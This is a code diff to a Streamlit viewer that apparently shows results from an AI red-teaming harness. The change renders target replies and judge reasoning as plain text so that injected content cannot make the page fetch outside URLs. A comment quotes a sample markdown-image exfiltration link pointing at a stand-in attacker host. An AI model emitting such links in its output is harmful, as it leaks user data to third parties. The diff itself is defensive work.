@@ -65,12 +65,15 @@ def page_detail(infos: list[dd.ReportInfo]) -> None:
         return
     pid = st.selectbox("Result", ids, key="detail-result")
     row = next(r for r in report["results"] if str(r.get("payload_id")) == pid)
-    st.caption(f"{row.get('name')} | {dd.result_state(row)} | {row.get('severity')} | {row.get('category')}")
+    # Report text is untrusted (target replies, judge reasoning quoting them): plain text only, so a
+    # markdown image such as ![](https://attacker/?d=...) is never fetched by the reviewer's browser.
+    st.text(f"{row.get('name')} | {dd.result_state(row)} | {row.get('severity')} | {row.get('category')}")
     for msg in dd.transcript(row):
         with st.chat_message("user" if msg["role"] == "user" else "assistant"):
             st.text(str(msg["content"]))
     if row.get("reasoning"):
-        st.markdown(f"**Verdict reasoning:** {row['reasoning']}")
+        st.markdown("**Verdict reasoning:**")
+        st.text(str(row["reasoning"]))
     if row.get("attack"):
         with st.expander("Adaptive attack log"):
             st.json(row["attack"])
